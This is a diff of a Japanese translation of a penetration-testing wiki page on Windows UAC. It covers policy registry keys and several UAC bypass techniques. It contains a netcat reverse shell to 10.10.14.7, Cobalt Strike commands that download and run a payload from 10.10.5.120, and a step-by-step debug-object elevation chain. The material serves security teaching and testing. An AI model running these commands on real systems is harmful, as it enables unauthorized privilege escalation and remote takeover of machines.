@@ -1,61 +1,61 @@
-# UAC - ユーザーアカウント制御
+# <span class="translation-source-anchor" id="uac---user-account-control"></span>UAC - ユーザーアカウント制御
 
 {{#include ../../banners/hacktricks-training.md}}
 
 ## UAC
 
-[ユーザーアカウント制御 (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) は、**昇格された操作に対する同意プロンプト**を表示する機能です。アプリケーションには異なる `integrity` レベルがあり、**高レベル**のプログラムは、**システムを危険にさらす可能性のあるタスク**を実行できます。UAC が有効な場合、管理者がアプリケーションやタスクにシステムへの管理者レベルのアクセスを明示的に許可しない限り、アプリケーションとタスクは常に**非管理者アカウントのセキュリティコンテキストで実行**されます。これは、意図しない変更から管理者を守るための利便性機能ですが、セキュリティ境界とは見なされません。<sup>[[2]](#references)</sup>
+[ユーザー アカウント制御 (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works)は、**権限昇格を伴う操作に対する同意プロンプト**を表示する機能です。アプリケーションには異なる`integrity`レベルがあり、**高いレベル**のプログラムは、**システムを危険にさらす可能性のある**タスクを実行できます。UAC が有効になっている場合、管理者が明示的に承認し、アプリケーションやタスクがシステムへの管理者レベルのアクセス権を得て実行できるようにしない限り、アプリケーションとタスクは常に**非管理者アカウントのセキュリティ コンテキストで実行されます**。これは、管理者を意図しない変更から保護する利便性機能ですが、セキュリティ境界とは見なされません。<sup>[[2]](#references)</sup>
 
-integrity レベルの詳細については、以下を参照してください。
+整合性レベルの詳細については、次を参照してください。
 
 
 {{#ref}}
 ../windows-local-privilege-escalation/integrity-levels.md
 {{#endref}}
 
-UAC が有効な場合、管理者ユーザーには 2 つのトークンが付与されます。通常の操作を medium integrity で実行するための標準ユーザートークンと、admin 権限を持つトークンです。
+UAC が有効な場合、管理者ユーザーには 2 つのトークンが付与されます。通常の操作を中程度の整合性で行うための標準ユーザー トークンと、管理者特権を持つトークンです。
 
-この [ページ](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works)では、ログオンプロセス、ユーザーエクスペリエンス、UAC アーキテクチャを含め、UAC の仕組みについて詳しく説明しています。<sup>[[2]](#references)</sup> 管理者は、ローカルレベル (secpol.msc を使用) で組織に応じた UAC の動作をセキュリティポリシーで設定できます。または、Active Directory ドメイン環境で Group Policy Objects (GPO) を通じて設定し、適用することもできます。各種設定の詳細は[こちら](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings)で説明されています。UAC には設定可能な Group Policy 設定が 10 個あります。次の表に詳細を示します。
+[このページ](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works)では、ログオン プロセスやユーザー エクスペリエンス、UAC アーキテクチャを含め、UAC の動作について詳しく説明しています。<sup>[[2]](#references)</sup>管理者はセキュリティ ポリシーを使用して、組織に合わせた UAC の動作をローカル レベル (secpol.msc を使用) で構成したり、Active Directory ドメイン環境でグループ ポリシー オブジェクト (GPO) を通じて構成し、展開したりできます。さまざまな設定については、[こちら](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings)で詳しく説明しています。UAC には、設定可能なグループ ポリシー設定が 10 個あります。以下の表に詳細を示します。
 
-| Group Policy 設定                                                                                                                                                                                                                                                                                                                                                           | レジストリキー                | デフォルト設定                                              |
+| グループ ポリシーの設定                                                                                                                                                                                                                                                                                                                                                           | レジストリ キー                | 既定の設定                                              |
 | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ | --------------------------- | ------------------------------------------------------------ |
-| [ユーザーアカウント制御: 組み込み Administrator アカウントの Admin Approval Mode](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-admin-approval-mode-for-the-built-in-administrator-account)                                                                                                           | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\FilterAdministratorToken`   | `0` (無効)                                             |
-| [ユーザーアカウント制御: Admin Approval Mode の管理者に対する昇格プロンプトの動作](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-behavior-of-the-elevation-prompt-for-administrators-in-admin-approval-mode)                                                                     | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorAdmin` | `5` (セキュリティで保護されたデスクトップで、Windows 以外のバイナリに対する同意を求める) |
-| [ユーザーアカウント制御: 標準ユーザーに対する昇格プロンプトの動作](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-behavior-of-the-elevation-prompt-for-standard-users)                                                                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorUser`  | `1` (セキュリティで保護されたデスクトップで資格情報を求める)         |
-| [ユーザーアカウント制御: アプリケーションのインストールを検出して昇格を求める](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-detect-application-installations-and-prompt-for-elevation)                                                                                                 | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableInstallerDetection`   | `1` (有効。Enterprise ではデフォルトで無効)           |
-| [ユーザーアカウント制御: 署名され検証された実行可能ファイルのみを昇格させる](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-only-elevate-executables-that-are-signed-and-validated)                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ValidateAdminCodeSignatures` | `0` (無効)                                             |
-| [ユーザーアカウント制御: 安全な場所にインストールされた UIAccess アプリケーションのみを昇格させる](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-only-elevate-uiaccess-applications-that-are-installed-in-secure-locations)                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableSecureUIAPaths`       | `1` (有効)                                              |
-| [ユーザーアカウント制御: すべての管理者を Admin Approval Mode で実行する](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-run-all-administrators-in-admin-approval-mode)                                                                                                                            | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableLUA`                  | `1` (有効)                                              |
-| [ユーザーアカウント制御: UIAccess アプリケーションがセキュリティで保護されたデスクトップを使用せずに昇格を求めることを許可する](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-allow-uiaccess-applications-to-prompt-for-elevation-without-using-the-secure-desktop)                                   | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableUIADesktopToggle`     | `0` (無効)                                             |
-| [ユーザーアカウント制御: 昇格を求める際にセキュリティで保護されたデスクトップに切り替える](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-switch-to-the-secure-desktop-when-prompting-for-elevation)                                                                               | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\PromptOnSecureDesktop`      | `1` (有効)                                              |
-| [ユーザーアカウント制御: ファイルやレジストリへの書き込み失敗をユーザーごとの場所に仮想化する](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-virtualize-file-and-registry-write-failures-to-per-user-locations)                                                                     | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableVirtualization`       | `1` (有効)                                              |
+| [ユーザー アカウント制御: ビルトイン Administrator アカウントの管理者承認モード](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-admin-approval-mode-for-the-built-in-administrator-account)                                                                                                           | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\FilterAdministratorToken`   | `0` (無効)                                             |
+| [ユーザー アカウント制御: 管理者承認モードの管理者に対する昇格プロンプトの動作](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-behavior-of-the-elevation-prompt-for-administrators-in-admin-approval-mode)                                                                     | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorAdmin` | `5` (セキュア デスクトップで、Windows 以外のバイナリに対する同意を求める) |
+| [ユーザー アカウント制御: 標準ユーザーに対する昇格プロンプトの動作](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-behavior-of-the-elevation-prompt-for-standard-users)                                                                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorUser`  | `1` (セキュア デスクトップで資格情報を求める)         |
+| [ユーザー アカウント制御: アプリケーションのインストールを検出し、昇格を求める](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-detect-application-installations-and-prompt-for-elevation)                                                                                                 | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableInstallerDetection`   | `1` (有効。Enterprise では既定で無効)           |
+| [ユーザー アカウント制御: 署名され、検証された実行可能ファイルのみを昇格する](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-only-elevate-executables-that-are-signed-and-validated)                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ValidateAdminCodeSignatures` | `0`（無効）                                             |
+| [ユーザー アカウント制御: セキュリティで保護された場所にインストールされた UIAccess アプリケーションのみを昇格する](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-only-elevate-uiaccess-applications-that-are-installed-in-secure-locations)                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableSecureUIAPaths`       | `1`（有効）                                              |
+| [ユーザー アカウント制御: すべての管理者を管理者承認モードで実行する](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-run-all-administrators-in-admin-approval-mode)                                                                                                                            | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableLUA`                  | `1`（有効）                                              |
+| [ユーザー アカウント制御: UIAccess アプリケーションがセキュリティで保護されたデスクトップを使用せずに昇格を求めることを許可する](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-allow-uiaccess-applications-to-prompt-for-elevation-without-using-the-secure-desktop)                                   | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableUIADesktopToggle`     | `0`（無効）                                             |
+| [ユーザー アカウント制御: 昇格を求めるときにセキュリティで保護されたデスクトップに切り替える](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-switch-to-the-secure-desktop-when-prompting-for-elevation)                                                                               | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\PromptOnSecureDesktop`      | `1`（有効）                                              |
+| [ユーザー アカウント制御: ファイルおよびレジストリへの書き込み失敗をユーザーごとの場所に仮想化する](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-virtualize-file-and-registry-write-failures-to-per-user-locations)                                                                     | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableVirtualization`       | `1`（有効）                                              |
 
-### Windows へのソフトウェアインストールに関するポリシー
+### <span class="translation-source-anchor" id="policies-for-installing-software-on-windows"></span>Windows でのソフトウェアのインストールに関するポリシー
 
-**ローカルセキュリティポリシー** (ほとんどのシステムでは「secpol.msc」) は、デフォルトで**非管理者ユーザーによるソフトウェアのインストールを禁止する**ように設定されています。つまり、非管理者ユーザーがソフトウェアのインストーラーをダウンロードできても、admin アカウントなしでは実行できません。
+**ローカル セキュリティ ポリシー**（ほとんどのシステムでは「secpol.msc」）は、既定で**管理者以外のユーザーによるソフトウェアのインストールを防止する**ように構成されています。つまり、管理者以外のユーザーがソフトウェアのインストーラーをダウンロードできても、管理者アカウントがなければ実行できません。
 
-### UAC に昇格を求めさせるレジストリキー
+### <span class="translation-source-anchor" id="registry-keys-to-force-uac-to-ask-for-elevation"></span>UAC に昇格を求めさせるレジストリ キー
 
-admin 権限を持たない標準ユーザーは、「標準」アカウントが特定の操作を実行しようとした際に、UAC に**資格情報を求めさせる**ことができます。この操作には特定の**レジストリキー**の変更が必要であり、admin 権限が必要です。ただし、**UAC bypass** がある場合や、攻撃者がすでに admin としてログインしている場合は除きます。
+管理者権限のない標準ユーザーとして、特定の操作を実行しようとしたときに、UAC が「標準」アカウントに**資格情報の入力を求める**ようにできます。この操作には特定の**レジストリ キー**の変更が必要であり、**UAC バイパス**があるか、攻撃者がすでに管理者としてログインしていない限り、管理者権限が必要です。
 
-ユーザーが **Administrators** グループに属していても、これらの変更により、管理操作を実行するには**アカウントの資格情報を再入力**する必要があります。
+ユーザーが**Administrators**グループに属している場合でも、これらの変更によって、管理操作を行うには**アカウントの資格情報を再入力**する必要が生じます。
 
-**実際には、昇格されたトークン、UAC bypass、またはこれらのキーを変更できる設定ミスがすでにある場合にのみ役立ちます。それ以外の場合、レジストリへの書き込み自体がブロックされます。**
+**実際には、昇格トークン、UAC バイパス、またはこれらのキーを変更できる設定ミスをすでに利用できる場合にのみ有効です。そうでなければ、レジストリへの書き込み自体がブロックされます。**
 
-変更する必要があるレジストリキーとエントリは次のとおりです (括弧内はデフォルト値)。
+変更が必要なレジストリ キーとエントリは次のとおりです（括弧内は既定値）。
 
 - `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System`:
   - `ConsentPromptBehaviorUser` = 1 (3)
   - `ConsentPromptBehaviorAdmin` = 1 (5)
   - `PromptOnSecureDesktop` = 1 (1)
 
-これは Local Security Policy ツールから手動で設定することもできます。変更後、管理操作を実行する際に資格情報の再入力が求められます。
+ローカル セキュリティ ポリシー ツールを使用して、手動で変更することもできます。変更すると、管理操作の際にユーザーは資格情報の再入力を求められます。
 
-### 注意
+### <span class="translation-source-anchor" id="note"></span>注
 
-**User Account Control はセキュリティ境界ではありません。** したがって、標準ユーザーは local privilege escalation exploit なしにアカウントから抜け出し、管理者権限を得ることはできません。
+**ユーザー アカウント制御はセキュリティ境界ではありません。** したがって、標準ユーザーがローカル権限昇格の脆弱性を悪用せずに、自分のアカウントから脱出して管理者権限を得ることはできません。
 
-### ユーザーに「コンピューターへの完全なアクセス」を求める
+### <span class="translation-source-anchor" id="ask-for-full-computer-access-to-a-user"></span>ユーザーに「コンピューターへの完全なアクセス」を求める
 
 ```powershell
 hostname | Set-Clipboard
@@ -66,36 +66,36 @@ New-PSSession -Name "Case ID: 1527846" -ComputerName hostname
 Enter-PSSession -ComputerName hostname
 ```
 
-### UAC 権限
+### <span class="translation-source-anchor" id="uac-privileges"></span>UAC の特権
 
-- Internet Explorer Protected Mode は整合性チェックを使用し、高い整合性レベルのプロセス（Web ブラウザーなど）が、低い整合性レベルのデータ（一時インターネットファイルフォルダーなど）にアクセスするのを防ぎます。これは、ブラウザーを低い整合性レベルのトークンで実行することで実現します。ブラウザーが低い整合性レベルのゾーンに保存されたデータにアクセスしようとすると、オペレーティングシステムがプロセスの整合性レベルを確認し、それに応じてアクセスを許可します。この機能により、リモートコード実行攻撃がシステム上の機密データにアクセスするのを防ぎます。
-- ユーザーが Windows にログオンすると、システムはユーザーの権限の一覧を含むアクセストークンを作成します。権限は、ユーザーの権利と機能の組み合わせとして定義されます。トークンにはユーザーの資格情報の一覧も含まれており、これらの資格情報は、コンピューターやネットワーク上のリソースに対してユーザーを認証するために使用されます。
+- Internet Explorer の保護モードでは、整合性チェックを使用して、高い整合性レベルのプロセス（Web ブラウザーなど）が低い整合性レベルのデータ（一時インターネット ファイル フォルダーなど）にアクセスするのを防ぎます。これは、ブラウザーを低い整合性レベルのトークンで実行することで実現されます。ブラウザーが低い整合性レベルの領域に保存されたデータへのアクセスを試みると、オペレーティング システムはプロセスの整合性レベルを確認し、それに応じてアクセスを許可します。この機能は、リモートコード実行攻撃によってシステム上の機密データにアクセスされるのを防ぐのに役立ちます。
+- ユーザーが Windows にログオンすると、システムはユーザーの特権の一覧を含むアクセス トークンを作成します。特権とは、ユーザーの権利と機能を組み合わせたものとして定義されます。トークンにはユーザーの資格情報の一覧も含まれています。これらの資格情報は、コンピューターやネットワーク上のリソースに対してユーザーを認証するために使用されます。
 
-### Autoadminlogon
+### <span class="translation-source-anchor" id="autoadminlogon"></span>自動管理者ログオン
 
-Windows の起動時に特定のユーザーを自動的にログオンさせるには、**`AutoAdminLogon` レジストリキー**を設定します。これはキオスク環境やテスト目的で便利です。レジストリにパスワードが露出するため、安全なシステムでのみ使用してください。
+起動時に特定のユーザーが Windows に自動的にログオンするよう設定するには、**`AutoAdminLogon` レジストリ キー**を設定します。これはキオスク環境やテスト目的に便利です。レジストリにパスワードが保存されるため、セキュリティで保護されたシステムでのみ使用してください。
 
-レジストリエディターまたは `reg add` を使用して、次のキーを設定します。
+レジストリ エディターまたは `reg add` を使用して、次のキーを設定します。
 
 - `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon`:
   - `AutoAdminLogon` = 1
-  - `DefaultUsername` = username
-  - `DefaultPassword` = password
+  - `DefaultUsername` = ユーザー名
+  - `DefaultPassword` = パスワード
 
 通常のログオン動作に戻すには、`AutoAdminLogon` を 0 に設定します。
 
-## UAC bypass
+## <span class="translation-source-anchor" id="uac-bypass"></span>UAC バイパス
 
 > [!TIP]
-> 被害者の画面を操作できる場合、UAC bypass は簡単です。UAC プロンプトが表示されたら「はい」をクリックするだけです。
+> 被害者の画面を操作できる場合、UAC バイパスは簡単です。UAC プロンプトが表示されたときに「はい」をクリックするだけです。
 
-UAC bypass が必要となるのは、**UAC が有効で、プロセスが中程度の整合性コンテキストで実行されており、ユーザーが Administrators グループに属している場合**です。
+UAC バイパスが必要となるのは、次の状況です。**UAC が有効で、プロセスが中程度の整合性レベルで実行されており、ユーザーが Administrators グループに属している**。
 
-**最高のセキュリティレベル（Always）では、他のレベル（Default）よりも UAC bypass がはるかに困難**であることに注意してください。
+**UAC のセキュリティ レベルが最高（常に通知）の場合、他のレベル（既定）の場合よりもバイパスははるかに困難です。**
 
-### 中程度の整合性レベルのシェルからの迅速なトリアージ
+### <span class="translation-source-anchor" id="fast-triage-from-a-medium-integrity-shell"></span>中程度の整合性レベルのシェルから迅速にトリアージする
 
-bypass を試す前に、適切な状況にあることを確認し、ホストのビルドに対応する既知の動作する手法を調べます。
+バイパスを試す前に、状況が適切かどうかを確認し、ホストのビルドを既知の有効な手法に照らし合わせます。
 
 ```powershell
 whoami /groups
@@ -106,14 +106,14 @@ powershell -c "Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVers
 schtasks /Query /TN "\Microsoft\Windows\DiskCleanup\SilentCleanup"
 ```
 
-実用上の注意:
-- `EnableLUA=0` の場合、bypass は不要です。任意の admin token から high integrity を直接要求できます。
-- `ConsentPromptBehaviorAdmin=2` または `5` は、auto-elevate / COM ベースの bypasses でよく見られるシナリオです。
-- `Always Notify` はハードルを上げますが、失敗すると決めつけず、対象の build で実際にテストしてください。UACME は、最新の Windows build でも `AlwaysNotify compatible` な手法をいくつか追跡しています。<sup>[[3]](#references)</sup>
+実践的な注意点：
+- `EnableLUA=0` の場合、バイパスは不要です。任意の管理者トークンから高い整合性レベルを直接要求できます。
+- `ConsentPromptBehaviorAdmin=2` または `5` は、自動昇格／COM ベースのバイパスでよくある状況です。
+- `Always Notify`ではハードルが上がりますが、失敗すると決めつけず、対象のビルドで実際に試してください。UACME では、最新の Windows ビルドでも一部の `AlwaysNotify compatible`手法が引き続き追跡されています。<sup>[[3]](#references)</sup>
 
-### UAC が無効の場合
+### <span class="translation-source-anchor" id="uac-disabled"></span>UAC が無効
 
-UAC がすでに無効（`ConsentPromptBehaviorAdmin` が **`0`**）なら、次のような方法で admin privileges を持つ reverse shell（high integrity level）を **実行できます**。
+UAC がすでに無効（`ConsentPromptBehaviorAdmin` が **`0`**）であれば、次のような方法で**管理者権限でリバースシェルを実行**できます（高整合性レベル）。
 
 ```bash
 #Put your reverse shell instead of "calc.exe"
@@ -121,28 +121,28 @@ Start-Process powershell -Verb runAs "calc.exe"
 Start-Process powershell -Verb runAs "C:\Windows\Temp\nc.exe -e powershell 10.10.14.7 4444"
 ```
 
-#### UAC bypass with token duplication
+#### <span class="translation-source-anchor" id="uac-bypass-with-token-duplication"></span>トークン複製による UAC バイパス
 
 - [https://ijustwannared.team/2017/11/05/uac-bypass-with-token-duplication/](https://ijustwannared.team/2017/11/05/uac-bypass-with-token-duplication/)
 - [https://www.tiraniddo.dev/2018/10/farewell-to-token-stealing-uac-bypass.html](https://www.tiraniddo.dev/2018/10/farewell-to-token-stealing-uac-bypass.html)
 
-### Local RPC + 再利用可能な debug object
+### <span class="translation-source-anchor" id="local-rpc--reusable-debug-object"></span>ローカル RPC + 再利用可能なデバッグオブジェクト
 
-AppInfo の local RPC インターフェース `201ef99a-7fa0-444c-9399-19ba84f12a1a` は、debug を有効にしてプロセスを作成できます。同じスレッド上で debug により作成されたプロセスは、そのスレッドの debug object を共有します。作成時の debug event には、RPC の結果自体が制限付きアクセスしか許可しない場合でも、フルアクセスのプロセスハンドルが含まれます。これにより、Administrators グループに属する medium-integrity ユーザーが、debug object の再利用を UAC primitive として利用できます。<sup>[[11]](#references)[[12]](#references)</sup>
+AppInfo のローカル RPC インターフェイス `201ef99a-7fa0-444c-9399-19ba84f12a1a` では、デバッグを有効にしたプロセスを作成できます。同じスレッド上でデバッグ付きで作成されたプロセスは、そのスレッドのデバッグオブジェクトを共有します。作成時のデバッグイベントには、RPC の戻り値自体が制限付きアクセスしか与えない場合でも、フルアクセスのプロセスハンドルが含まれます。これにより、デバッグオブジェクトの再利用が、Administrators グループに属する中整合性レベルのユーザーにとって UAC を突破する手段になります。<sup>[[11]](#references)[[12]](#references)</sup>
 
-実用的な chain は次のとおりです。<sup>[[11]](#references)[[12]](#references)</sup>
+実用的な手順は次のとおりです。<sup>[[11]](#references)[[12]](#references)</sup>
 
-1. local RPC メソッド（直接または `NdrAsyncClientCall` 経由）を呼び出し、debug を有効にして非昇格の使い捨てプロセスを作成する。
-2. `NtQueryInformationProcess` で `ProcessDebugObjectHandle` を問い合わせ、`NtRemoveProcessDebug` で切り離して object を保持し、使い捨てプロセスを終了する。
-3. 同じ RPC インターフェースを使って、信頼された auto-elevated プロセスを作成し、`DbgUiSetThreadDebugObject` を通じて保存した object を呼び出し元のスレッドに関連付ける。
-4. `WaitForDebugEvent` を呼び出して `CREATE_PROCESS_DEBUG_EVENT` のプロセスハンドルを取得し、続行前に `NtDuplicateObject` で複製する。
-5. 複製したハンドルを `UpdateProcThreadAttribute(PROC_THREAD_ATTRIBUTE_PARENT_PROCESS, ...)` に渡し、拡張 startup-info 構造体を使って payload を起動する。これにより、昇格したプロセスのコンテキストを再利用しつつ、子プロセスに信頼されているように見える親プロセス関係を与えられる。
+1. ローカル RPC メソッドを（直接、または `NdrAsyncClientCall` 経由で）呼び出し、デバッグを有効にした非昇格の使い捨てプロセスを作成します。
+2. `NtQueryInformationProcess` で `ProcessDebugObjectHandle` を照会し、`NtRemoveProcessDebug` でデタッチしてオブジェクトを保持した後、使い捨てプロセスを終了します。
+3. 同じ RPC インターフェイスを使って、信頼された自動昇格プロセスを作成し、保存したオブジェクトを `DbgUiSetThreadDebugObject` で呼び出し元スレッドに関連付けます。
+4. `WaitForDebugEvent` を呼び出し、`CREATE_PROCESS_DEBUG_EVENT` のプロセスハンドルを取得します。続行する前に、`NtDuplicateObject` で複製します。
+5. 複製したハンドルを `UpdateProcThreadAttribute(PROC_THREAD_ATTRIBUTE_PARENT_PROCESS, ...)` に渡し、拡張スタートアップ情報構造体を使ってペイロードを起動します。これにより、昇格済みプロセスのコンテキストを再利用できると同時に、子プロセスに信頼されているように見える親子関係を与えられます。
 
-auto-elevated binary だけでなく、短い一連の動作を探してください。local AppInfo RPC によるプロセス作成、`ProcessDebugObjectHandle` の問い合わせ、debugger の detach/reattach、直後の creation-debug event、ハンドルの複製、および記録された親プロセスが作成 API を実行したプロセスと一致しない子プロセスに注目します。<sup>[[12]](#references)</sup>
+自動昇格バイナリだけでなく、次の一連の短い動作を探します。ローカル AppInfo RPC によるプロセス作成、`ProcessDebugObjectHandle` の照会、デバッガーのデタッチと再アタッチ、直後の作成デバッグイベント、ハンドルの複製、そして、記録された親プロセスが、作成 API を実行したプロセスと一致しない子プロセスです。<sup>[[12]](#references)</sup>
 
-### **ごく**基本的な UAC「bypass」（ファイルシステムへの完全なアクセス）
+### <span class="translation-source-anchor" id="very-basic-uac-bypass-full-file-system-access"></span>**ごく**基本的な UAC「バイパス」（ファイルシステム全体へのアクセス）
 
-Administrators グループに属するユーザーの shell がある場合、SMB（ファイルシステム）経由で共有されている **C$ を新しいディスクにローカルでマウント**すれば、**ファイルシステム内のすべてのものにアクセスできます**（Administrator のホームフォルダーも含む）。
+Administrators グループに属するユーザーのシェルを持っている場合、SMB 経由で共有されている **C$ を**新しいディスクにローカルでマウントでき、**ファイルシステム内のすべてにアクセス**できます（Administrator のホームフォルダーも含む）。
 
 > [!WARNING]
 > **この手法はもう機能しないようです**
@@ -155,9 +155,9 @@ cd C$
 dir \\127.0.0.1\c$\Users\Administrator\Desktop
 ```
 
-### Cobalt StrikeによるUAC bypass
+### <span class="translation-source-anchor" id="uac-bypass-with-cobalt-strike"></span>Cobalt Strike による UAC バイパス
 
-Cobalt Strikeの手法は、UACが最高のセキュリティレベルに設定されていない場合にのみ機能します。
+Cobalt Strike の手法は、UAC が最高のセキュリティレベルに設定されていない場合にのみ機能します
 
 ```bash
 # UAC bypass via token duplication
@@ -171,27 +171,27 @@ runasadmin uac-token-duplication powershell.exe -nop -w hidden -c "IEX ((new-obj
 runasadmin uac-cmstplua powershell.exe -nop -w hidden -c "IEX ((new-object net.webclient).downloadstring('http://10.10.5.120:80/b'))"
 ```
 
-**Empire**と**Metasploit**には、**UAC**を**bypass**するためのモジュールもいくつかあります。
+**Empire** と **Metasploit** にも、**UAC** を**バイパス**するモジュールがいくつかあります。
 
-### Elevated COM interfaces (`ICMLuaUtil` / `CMSTPLUA`)
+### <span class="translation-source-anchor" id="elevated-com-interfaces-icmluautil--cmstplua"></span>昇格された COM インターフェイス（`ICMLuaUtil` / `CMSTPLUA`）
 
-Auto-elevated COM objectsは、最新ビルドでも実用的なUAC attack surfaceとして残っています。`ICMLuaUtil`は、現在のWindowsブランチでも動作するとUACMEで追跡されています。また、攻撃ツールでは、インタラクティブなデスクトッププロセスと64-bit実行を組み合わせ、場合によってはCOM Elevation Monikerを呼び出す前にPEB/process masqueradingを行うことで、`CMSTPLUA`への対応が続けられています。<sup>[[3]](#references)</sup>
+自動昇格する COM オブジェクトは、現在のビルドでも実用的な UAC 攻撃対象であり続けています。`ICMLuaUtil`は、現在の Windows 系統でも動作すると UACME に記録されており、攻撃ツールは、対話型デスクトッププロセスと`CMSTPLUA`を組み合わせるなどして、その手法を進化させ続けています、64 ビットでの実行、場合によっては COM Elevation Moniker を呼び出す前の PEB／プロセスの偽装も組み合わせて<sup>[[3]](#references)</sup>
 
-実践的なヒント:
-- ユーザーの**interactive session**で、**64-bit**プロセスを優先してください（通常は`explorer.exe`またはその子プロセス）。
-- raw shellで失敗した場合は、単純な`CreateProcess`ラッパーではなく、BOF / UACME実装から再試行してください。
-- 子プロセスは**別の昇格プロセス**として実行されることを想定してください。多くのBOFは、現在のbeaconをその場で昇格させません。
+実践的なヒント：
+- ユーザーの**対話型セッション**（通常は`explorer.exe`またはその子プロセス）で**64ビット**プロセスを優先してください。
+- 生のシェルで失敗する場合は、単純な`CreateProcess`ラッパーではなく、BOF / UACME の実装から再試行してください。
+- 子プロセスは**別の昇格済みプロセス**として実行されると想定してください。多くの BOF は、現在のビーコンをその場で昇格させません。
 
 ### KRBUACBypass
 
-[https://github.com/wh0amitz/KRBUACBypass](https://github.com/wh0amitz/KRBUACBypass)にあるドキュメントとツール
+ドキュメントとツールは[https://github.com/wh0amitz/KRBUACBypass](https://github.com/wh0amitz/KRBUACBypass)に
 
-### UAC bypass exploits
+### <span class="translation-source-anchor" id="uac-bypass-exploits"></span>UAC バイパスの悪用
 
-[**UACME**](https://github.com/hfiref0x/UACME)は、UAC bypass techniquesのコレクションです。Visual StudioまたはMSBuildでコンパイルしてください。ビルドによって複数の実行ファイル（例: `Source\Akagi\output\x64\Debug\Akagi.exe`）が作成されるため、対象のビルドに適したmethodを選択してください。<sup>[[3]](#references)</sup>\
-注意してください。一部のbypassは、ユーザーに気づかれる可能性のある表示プログラムやプロンプトを起動します。<sup>[[3]](#references)</sup>
